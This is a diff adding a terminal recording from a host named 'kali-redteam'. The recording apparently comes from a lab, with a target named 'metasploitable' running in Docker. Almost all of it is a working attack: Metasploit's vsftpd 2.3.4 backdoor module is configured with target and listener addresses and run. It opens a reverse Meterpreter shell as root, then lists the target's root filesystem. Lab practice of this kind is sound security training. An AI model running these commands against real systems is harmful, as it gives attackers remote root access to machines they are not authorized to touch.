@@ -1,0 +1,110 @@
+Script started on 2026-12-07 22:47:15+00:00 [TERM="xterm" TTY="/dev/pts/1" COLUMNS="205" LINES="48"]
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m >[;94m└─[1;31m#[0m [C[7mmsfconsole[27m[C[C[C[C[Cmsfconsole[;94m└─[1;31m#[0m [C[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m [C[1P[;94m└─[1;31m#[0m 
+[?2004lMetasploit tip: The use command supports fuzzy searching to try and 
+select the intended module, e.g., use kerberos/get_ticket or use 
+kerberos forge silver ticket
+[*] Starting the Metasploit Framework console.../[*] Starting the Metasploit Framework console...-[*] Starting the Metasploit Framework console...\[*] starting the Metasploit Framework console...|[*] STarting the Metasploit Framework console.../[*] StArting the Metasploit Framework console...-[*] StaRting the Metasploit Framework console...\[*] StarTing the Metasploit Framework console...|                                                  
+[0m[36m[0m[31m
+      .:okOOOkdc'           'cdkOOOko:.
+    .xOOOOOOOOOOOOc       cOOOOOOOOOOOOx.
+   :OOOOOOOOOOOOOOOk,   ,kOOOOOOOOOOOOOOO:
+  'OOOOOOOOOkkkkOOOOO: :OOOOOOOOOOOOOOOOOO'
+  oOOOOOOOO.[0m[1mMMMM[0m[31m.oOOOOoOOOOl.[0m[1mMMMM[0m[31m,OOOOOOOOo
+  dOOOOOOOO.[0m[1mMMMMMM[0m[31m.cOOOOOc.[0m[1mMMMMMM[0m[31m,OOOOOOOOx
+  lOOOOOOOO.[0m[1mMMMMMMMMM[0m[31m;d;[0m[1mMMMMMMMMM[0m[31m,OOOOOOOOl
+  .OOOOOOOO.[0m[1mMMM[0m[31m.;[0m[1mMMMMMMMMMMM[0m[31m;[0m[1mMMMM[0m[31m,OOOOOOOO.
+   cOOOOOOO.[0m[1mMMM[0m[31m.OOc.[0m[1mMMMMM[0m[31m'oOO.[0m[1mMMM[0m[31m,OOOOOOOc
+    oOOOOOO.[0m[1mMMM[0m[31m.OOOO.[0m[1mMMM[0m[31m:OOOO.[0m[1mMMM[0m[31m,OOOOOOo
+     lOOOOO.[0m[1mMMM[0m[31m.OOOO.[0m[1mMMM[0m[31m:OOOO.[0m[1mMMM[0m[31m,OOOOOl
+      ;OOOO'[0m[1mMMM[0m[31m.OOOO.[0m[1mMMM[0m[31m:OOOO.[0m[1mMMM[0m[31m;OOOO;
+       .dOOo'[0m[1mWM[0m[31m.OOOOocccxOOOO.[0m[1mMX[0m[31m'xOOd.
+         ,kOl'[0m[1mM[0m[31m.OOOOOOOOOOOOO.[0m[1mM[0m[31m'dOk,
+           :kk;.OOOOOOOOOOOOO.;Ok:
+             ;kOOOOOOOOOOOOOOOk:
+               ,xOOOOOOOOOOOx,
+                 .lOOOOOOOl.
+                    ,dOd,
+                      .[0m[0m
+
+       =[ [33mmetasploit v6.5.9-dev[0m                                 ]
++ -- --=[ 2,720 exploits - 1,371 auxiliary - 2,651 payloads     ]
++ -- --=[ 436 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+[?1034h[4mmsf[0m [0m> use exploit/unix/ftp/vsftpd_234_backdoor
+[0m[1m[34m[*][0m Using configured payload cmd/linux/http/x86/meterpreter_reverse_tcp
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set RPORT 21
+[0mRPORT => 21
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> exploit
+[0m[1m[31m[-][0m 172.28.0.10:21 - Msf::OptionValidateError One or more options failed to validate: LHOST.
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set LHOST 172.28.0.20
+[0mLHOST => 172.28.0.20
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> expo[Kloit
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.20:4444 
+[1m[34m[*][0m 172.28.0.10:21 - Running automatic check ("set AutoCheck false" to disable)
+[1m[34m[*][0m 172.28.0.10:21 - FTP banner hints its vulnerable: 220 (vsFTPd 2.3.4)
+[1m[32m[+][0m 172.28.0.10:21 - The target appears to be vulnerable. vsftpd 2.3.4 banner detected; backdoor may be present
+[1m[32m[+][0m 172.28.0.10:21 - Backdoor has been spawned!
+[0m[0m[1m[34m[*][0m Meterpreter session 1 opened (172.28.0.20:4444 -> 172.28.0.10:60616) at 2026-12-07 22:48:37 +0000
+
+[0m[4mmeterpreter[0m > getuid
+[0mServer username: root
+[4mmeterpreter[0m > sysinfo
+[0mComputer     : metasploitable
+OS           : Ubuntu 8.04 (Linux 7.3.6-arch1-2)
+Architecture : x64
+BuildTuple   : i486-linux-musl
+Meterpreter  : x86/linux
+[4mmeterpreter[0m > pwd
+[0m/
+[4mmeterpreter[0m > ls
+[0mListing: /
+==========
+
+Mode              Size     Type  Last modified              Name
+----              ----     ----  -------------              ----
+100755/rwxr-xr-x  0        fil   2026-12-01 08:58:01 +0000  .dockerenv
+100700/rwx------  1205508  fil   2026-12-07 22:48:36 +0000  ClVVFsUW
+040755/rwxr-xr-x  4096     dir   2018-01-28 02:30:33 +0000  bin
+040755/rwxr-xr-x  4096     dir   2012-05-14 03:36:28 +0000  boot
+040755/rwxr-xr-x  4096     dir   2010-03-16 22:55:51 +0000  cdrom
+100600/rw-------  1499136  fil   2018-01-28 07:08:26 +0000  core
+040755/rwxr-xr-x  400      dir   2026-12-07 21:52:46 +0000  dev
+040755/rwxr-xr-x  4096     dir   2026-12-01 08:58:01 +0000  etc
+040755/rwxr-xr-x  4096     dir   2010-04-16 06:16:02 +0000  home
+040755/rwxr-xr-x  4096     dir   2010-03-16 22:57:40 +0000  initrd
+100644/rw-r--r--  7929183  fil   2012-05-14 03:35:56 +0000  initrd.img
+040755/rwxr-xr-x  4096     dir   2018-01-28 03:19:51 +0000  lib
+040700/rwx------  4096     dir   2010-03-16 22:55:15 +0000  lost+found
+040755/rwxr-xr-x  4096     dir   2010-03-16 22:55:52 +0000  media
+040755/rwxr-xr-x  4096     dir   2017-07-17 01:05:20 +0000  mnt
+100600/rw-------  17357    fil   2026-12-07 21:52:46 +0000  nohup.out
+040755/rwxr-xr-x  4096     dir   2010-03-16 22:57:39 +0000  opt
+040555/r-xr-xr-x  0        dir   2026-12-07 21:52:41 +0000  proc
+040755/rwxr-xr-x  4096     dir   2026-12-01 08:58:07 +0000  root
+040755/rwxr-xr-x  4096     dir   2012-05-14 01:54:53 +0000  sbin
+040755/rwxr-xr-x  4096     dir   2010-03-16 22:57:38 +0000  srv
+040555/r-xr-xr-x  0        dir   2026-12-07 21:52:41 +0000  sys
+041777/rwxrwxrwx  4096     dir   2026-12-07 22:42:14 +0000  tmp
+040755/rwxr-xr-x  4096     dir   2010-04-28 04:06:37 +0000  usr
+040755/rwxr-xr-x  4096     dir   2012-05-20 21:30:19 +0000  var
+100644/rw-r--r--  1987288  fil   2008-04-10 16:55:41 +0000  vmlinuz
+
+[4mmeterpreter[0m > exit
+[0m[1m[34m[*][0m Shutting down session: 1
+
+[1m[34m[*][0m 172.28.0.10 - Meterpreter session 1 closed.  Reason: Died
+[4mmsf[0m exploit([1m[31munix/ftp/vsftpd_234_backdoor[0m) [0m> exit
+[0m
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+[;94m└─[1;31m#[0m [;94m└─[1;31m#[0m e[;94m└─[1;31m#[0m [Cx[;94m└─[1;31m#[0m [C[Cit
+[?2004lexit
+
+Script done on 2026-12-07 22:49:46+00:00 [COMMAND_EXIT_CODE="0"]
